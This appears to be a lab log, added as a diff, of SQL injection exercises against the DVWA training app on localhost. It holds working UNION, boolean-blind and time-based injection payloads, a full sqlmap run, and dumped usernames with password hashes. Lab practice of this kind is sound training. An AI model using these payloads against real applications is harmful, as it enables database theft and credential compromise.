@@ -1,0 +1,131 @@
+
+===== PREPARACAO: login DVWA e nivel de seguranca low =====
+Login OK (admin/password), security=low
+
+===== TENTATIVA 1 - UNION-based (dump manual de credenciais) =====
+Parametro: id=1' UNION SELECT user,password FROM users-- -
+  linha 1: ID: 1' UNION SELECT user,password FROM users-- - | First name: admin | Surname: admin
+  linha 2: ID: 1' UNION SELECT user,password FROM users-- - | First name: admin | Surname: 5f4dcc3b5aa765d61d8327deb882cf99
+  linha 3: ID: 1' UNION SELECT user,password FROM users-- - | First name: gordonb | Surname: e99a18c428cb38d5f260853678922e03
+  linha 4: ID: 1' UNION SELECT user,password FROM users-- - | First name: 1337 | Surname: 8d3533d75ae2c3966d7e0d4fcc69216b
+  linha 5: ID: 1' UNION SELECT user,password FROM users-- - | First name: pablo | Surname: 0d107d09f5bbe40cade3de5c71e9e9b7
+  linha 6: ID: 1' UNION SELECT user,password FROM users-- - | First name: smithy | Surname: 5f4dcc3b5aa765d61d8327deb882cf99
+
+===== TENTATIVA 2 - sqlmap (enumeracao automatica e dump da tabela users) =====
+Cookie: PHPSESSID=577b58cb1c762230bf11628ce3a6df6b; security=low
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.10.8#stable}
+|_ -| . ["]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 16:53:15 /2026-11-17/
+
+[1/1] URL:
+GET http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
+Cookie: PHPSESSID=577b58cb1c762230bf11628ce3a6df6b; security=low
+do you want to test this URL? [Y/n/q]
+> Y
+[16:53:15] [INFO] testing URL 'http://127.0.0.1/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit'
+[16:53:15] [INFO] flushing session file
+[16:53:15] [INFO] using '/home/pedro.guest/.local/share/sqlmap/output/results-11172026_0453pm.csv' as the CSV results file in multiple targets mode
+[16:53:15] [INFO] testing connection to the target URL
+[16:53:15] [INFO] checking if the target is protected by some kind of WAF/IPS
+[16:53:15] [INFO] testing if the target URL content is stable
+[16:53:16] [INFO] target URL content is stable
+[16:53:16] [INFO] testing if GET parameter 'id' is dynamic
+[16:53:16] [WARNING] GET parameter 'id' does not appear to be dynamic
+[16:53:16] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[16:53:16] [INFO] testing for SQL injection on GET parameter 'id'
+[16:53:16] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[16:53:16] [WARNING] reflective value(s) found and filtering out
+[16:53:16] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[16:53:16] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[16:53:16] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[16:53:16] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[16:53:16] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[16:53:16] [INFO] testing 'H2 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)'
+[16:53:16] [INFO] testing 'Generic inline queries'
+[16:53:16] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[16:53:16] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[16:53:16] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[16:53:16] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[16:53:26] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? [Y/n] Y
+[16:53:26] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[16:53:26] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[16:53:26] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[16:53:26] [INFO] target URL appears to have 2 columns in query
+[16:53:26] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 69 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 5713 FROM (SELECT(!SLEEP(5)))pIVO) AND 'jdEQ'='jdEQ&Submit=Submit
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716b627071,0x746a6e5244646a7a6f736f5765617459726f484a786d647966475a524a744d4e6e56684b7a6d4f50,0x717a786a71),NULL-- -&Submit=Submit
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[16:53:26] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian
+web application technology: Apache 2.4.68
+back-end DBMS: MySQL >= 5.0.12 (MariaDB fork)
+[16:53:26] [INFO] fetching columns for table 'users' in database 'dvwa'
+[16:53:26] [INFO] fetching entries for table 'users' in database 'dvwa'
+[16:53:26] [INFO] recognized possible password hashes in column 'password'
+do you want to store hashes to a temporary file for eventual further processing with other tools [y/N] N
+do you want to crack them via a dictionary-based attack? [y/N/q] N
+Database: dvwa
+Table: users
+[5 entries]
++---------+--------+---------+----------------------------------+----------------------------------+-----------+------------+---------------------+--------------+-----------------+
+| user_id | role   | user    | avatar                           | password                         | last_name | first_name | last_login          | failed_login | account_enabled |
++---------+--------+---------+----------------------------------+----------------------------------+-----------+------------+---------------------+--------------+-----------------+
+| 1       | admin  | admin   | /dvwa/hackable/users/admin.jpg   | 5f4dcc3b5aa765d61d8327deb882cf99 | admin     | admin      | 2026-11-17 16:53:09 | 0            | 1               |
+| 2       | user   | gordonb | /dvwa/hackable/users/gordonb.jpg | e99a18c428cb38d5f260853678922e03 | Brown     | Gordon     | 2026-11-17 16:53:09 | 0            | 1               |
+| 3       | user   | 1337    | /dvwa/hackable/users/1337.jpg    | 8d3533d75ae2c3966d7e0d4fcc69216b | Me        | Hack       | 2026-11-17 16:53:09 | 0            | 1               |
+| 4       | user   | pablo   | /dvwa/hackable/users/pablo.jpg   | 0d107d09f5bbe40cade3de5c71e9e9b7 | Picasso   | Pablo      | 2026-11-17 16:53:09 | 0            | 1               |
+| 5       | user   | smithy  | /dvwa/hackable/users/smithy.jpg  | 5f4dcc3b5aa765d61d8327deb882cf99 | Smith     | Bob        | 2026-11-17 16:53:09 | 0            | 1               |
++---------+--------+---------+----------------------------------+----------------------------------+-----------+------------+---------------------+--------------+-----------------+
+
+[16:53:26] [INFO] table 'dvwa.users' dumped to CSV file '/home/pedro.guest/.local/share/sqlmap/output/127.0.0.1/dump/dvwa/users.csv'
+[16:53:26] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 28 times
+[16:53:26] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/pedro.guest/.local/share/sqlmap/output/results-11172026_0453pm.csv'
+
+[*] ending @ 16:53:26 /2026-11-17/
+
+
+===== TENTATIVA 3 - Boolean-based blind (extracao caracter a caracter) =====
+Prova de conceito: id=1' AND 1=1-- - (true) vs 1' AND 1=2-- - (false)
+  AND 1=1  => TRUE  (User ID exists in the database.)
+  AND 1=2  => FALSE (User ID is MISSING from the database.)
+Extraindo o primeiro username com SUBSTRING():
+  posicao 1 = 'a'  =>  a
+  posicao 2 = 'd'  =>  ad
+  posicao 3 = 'm'  =>  adm
+  posicao 4 = 'i'  =>  admi
+  posicao 5 = 'n'  =>  admin
+Username extraido: admin
+
+===== BONUS - Time-based blind (sqlmap --technique=T) =====
+[16:53:27] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[16:53:27] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[16:53:38] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 7289 FROM (SELECT(!SLEEP(5)))MKke) AND 'uFXM'='uFXM&Submit=Submit
+[16:53:58] [INFO] the back-end DBMS is MySQL
+do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n] Y
+back-end DBMS: MySQL >= 5.0.12 (MariaDB fork)
+
+===== FIM DOS TESTES =====
